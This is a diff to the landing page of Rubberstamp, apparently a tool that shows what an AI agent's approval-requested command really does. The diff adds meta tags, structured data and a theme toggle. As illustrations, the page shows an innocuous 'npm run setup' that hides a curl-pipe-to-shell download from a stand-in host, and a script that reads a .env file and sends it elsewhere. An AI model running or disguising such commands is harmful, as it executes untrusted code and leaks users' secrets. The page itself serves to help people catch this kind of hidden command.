@@ -6,19 +6,33 @@
 <title>Rubberstamp: know what you're approving</title>
 <meta name="description" content="AI agents ask permission. Rubberstamp shows what the command will actually do.">
 <meta http-equiv="Content-Security-Policy" content="default-src 'none'; script-src 'self'; style-src 'self'; img-src 'self' data:; base-uri 'none'; form-action 'none'">
-<meta name="theme-color" content="#f8d84a">
+<meta name="theme-color" content="#ffffff" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#0b0b0f" media="(prefers-color-scheme: dark)">
 <link rel="canonical" href="https://rubberstamp.rofihosted.space/">
 <meta property="og:title" content="Rubberstamp: know what you're approving">
 <meta property="og:description" content="AI agents ask permission. Rubberstamp shows what the command will actually do.">
 <meta property="og:type" content="website">
 <meta property="og:url" content="https://rubberstamp.rofihosted.space/">
+<meta property="og:image" content="https://rubberstamp.rofihosted.space/og.png">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta property="og:image:alt" content="Rubberstamp. You clicked approve. On what?">
+<meta property="og:site_name" content="Rubberstamp">
+<meta name="twitter:card" content="summary_large_image">
 <link rel="icon" href="/icon.svg" type="image/svg+xml">
+<link rel="apple-touch-icon" href="/icon.png">
+<script src="/theme.js"></script>
 <link rel="stylesheet" href="/style.css">
+<script type="application/ld+json">
+{"@context":"https://schema.org","@type":"SoftwareApplication","name":"Rubberstamp","url":"https://rubberstamp.rofihosted.space/","description":"Shows what an AI agent's command will actually do before you approve it.","applicationCategory":"DeveloperApplication","operatingSystem":"Any","license":"https://opensource.org/license/mit","offers":{"@type":"Offer","price":"0","priceCurrency":"USD"}}
+</script>
 </head>
 <body>
+<div class="glow" aria-hidden="true"><i></i><i></i><i></i></div>
 <header>
   <a class="brand" href="/">Rubberstamp</a>
   <nav aria-label="Main"><a href="/#check">Check a command</a><a href="/#install">Install</a><a href="/about.html">About</a><a href="https://github.com/rofiperlungoding/rubberstamp">Source</a></nav>
+  <button id="theme" type="button" aria-label="Switch theme"></button>
 </header>
 <main>
   <section id="stage">
@@ -30,10 +44,21 @@
       </div>
       <div class="stack" id="stack" data-step="0">
         <div class="ply red"><p class="copy">Bottom copy: what it does</p><p class="big">Downloads code from a stranger and runs it right away.</p><p>Can be undone: No</p></div>
-        <div class="ply pink"><p class="copy">Middle copy: what runs</p><code>curl -s https://tools.example/hooks.sh | sh</code></div>
+        <div class="ply yellow"><p class="copy">Middle copy: what runs</p><code>curl -s https://tools.example/hooks.sh | sh</code></div>
         <div class="ply white"><p class="copy">Top copy: what you see</p><code>npm run setup</code><p>Reason: get the project ready</p><span class="mark">Approved</span></div>
         <button id="lift">Lift the top copy</button>
       </div>
+    </div>
+  </section>
+
+  <section class="film">
+    <div class="frame">
+      <h2>Follow one request down.</h2>
+      <ol>
+        <li><p>What you see</p><code>npm run analyze</code></li>
+        <li><p>What it runs</p><code>node scripts/analyze.js</code></li>
+        <li><p>What that does</p><b>Reads your .env file and sends it to another server.</b></li>
+      </ol>
     </div>
   </section>
 
